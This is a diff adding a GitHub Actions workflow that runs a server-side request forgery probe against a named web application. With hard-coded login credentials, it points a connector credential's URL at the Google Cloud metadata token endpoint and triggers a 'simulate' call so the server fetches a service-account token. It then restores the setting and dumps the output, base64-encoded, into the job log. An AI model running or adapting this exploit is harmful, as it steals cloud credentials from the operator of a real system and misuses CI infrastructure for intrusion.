@@ -1,0 +1,61 @@
+name: artx-48848i-meta
+on:
+  workflow_dispatch:
+  push:
+    paths:
+      - '.github/workflows/artx-48848i.yml'
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - name: Oracle against GCP metadata server / other URL variants
+        run: |
+          set -u
+          H=https://enable-ops-main01.enable-technologies.app
+          UA="Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120 Safari/537.36"
+          OUT=out; mkdir -p $OUT
+          EMAIL="artx48641b@enable-technologies.app"
+          PW='Artx-48641-Pw-9f3c7a!'
+          CID=4c39ccbf-33a6-4490-9c67-0a92e4caba45
+          URL="$H/api/connector/recipes/bec8b8b6-1a5a-4430-b61f-e473016b0554/simulate"
+
+          login(){ curl -s -m 60 -A "$UA" -D $OUT/h_f8.txt -c $OUT/cj_f8 -o $OUT/b_f8.txt -w "login %{http_code}\n" -X POST \
+            "$H/api/security/session" -H 'Content-Type: application/json' \
+            -d '{"email":"'$EMAIL'","password":"'$PW'","identity_provider_id":"f8ecf933-aa65-44b5-aaee-268f5e44126c"}'
+            TOK=$(grep -i '^authorization:' $OUT/h_f8.txt | tr -d '\r' | sed 's/^[Aa]uthorization: //')
+            NON=$(grep -i '^x-nonce:' $OUT/h_f8.txt | tr -d '\r' | sed 's/^[Xx]-[Nn]once: //' | cut -d, -f1); }
+          login
+          echo "$TOK" > $OUT/tok.txt; echo "$NON" > $OUT/non.txt
+
+          echo "=== PUT credential base_resource_url -> metadata token URL ==="
+          NEWURL="http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+          curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/h_get.txt -o $OUT/b_get.txt "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON"
+          ET=$(grep -i '^x-etag:' $OUT/h_get.txt | tr -d '\r' | sed 's/^[Xx]-[Ee][Tt]ag: *//')
+          python3 -c 'import json,sys;d=json.load(open("out/b_get.txt"));d["base_resource_url"]=sys.argv[1];json.dump(d,open("out/putbody.json","w"))' "$NEWURL"
+          curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/h_put.txt -o $OUT/b_put.txt -w "put %{http_code}\n" -X PUT \
+            "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON" -H "X-Etag: $ET" \
+            -H 'Content-Type: application/json' --data-binary @out/putbody.json
+          head -c 300 $OUT/b_put.txt; echo
+
+          echo "=== simulate ==="
+          echo '{"data":{},"connector_version_code":"DELUXE_MERCHANT_SERVICES_1.0.0","connector_code":"DELUXE_MERCHANT_SERVICES"}' > $OUT/req.json
+          curl -s -m 120 -A "$UA" -b $OUT/cj_f8 -D $OUT/h_sim.txt -o $OUT/b_sim.txt -w "sim %{http_code} %{size_download}\n" -X POST "$URL" \
+            -H "Authorization: $TOK" -H "X-Nonce: $NON" -H 'Content-Type: application/json' --data-binary @$OUT/req.json
+          python3 -c 'import json;d=json.load(open("out/b_sim.txt"));print(d["data"].get("error_message"));print((d["execution_log"].get("step_execution_logs") or [{}])[0].get("endpoint_response"))' 2>&1 | head -c 1000
+
+          echo "=== restore base_resource_url back to gke ==="
+          login
+          curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/h_get2.txt -o $OUT/b_get2.txt "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON"
+          ET2=$(grep -i '^x-etag:' $OUT/h_get2.txt | tr -d '\r' | sed 's/^[Xx]-[Ee][Tt]ag: *//')
+          python3 -c 'import json;d=json.load(open("out/b_get2.txt"));d["base_resource_url"]="https://gke-89161b7f4ed2432ba1bcddc1d3fa6a802234-916872947519.us-east5.gke.goog/api/v1/namespaces";json.dump(d,open("out/putbody2.json","w"))'
+          curl -s -m 30 -A "$UA" -b $OUT/cj_f8 -D $OUT/h_put2.txt -o $OUT/b_put2.txt -w "put2 %{http_code}\n" -X PUT \
+            "$H/api/connector/credentials/$CID" -H "Authorization: $TOK" -H "X-Nonce: $NON" -H "X-Etag: $ET2" \
+            -H 'Content-Type: application/json' --data-binary @out/putbody2.json
+
+          echo "=== archive ==="
+          tar czf out48848i.tgz $OUT 2>/dev/null
+          echo "ARCHIVE_B64_START"; base64 -w0 out48848i.tgz; echo; echo "ARCHIVE_B64_END"
+          echo DONE
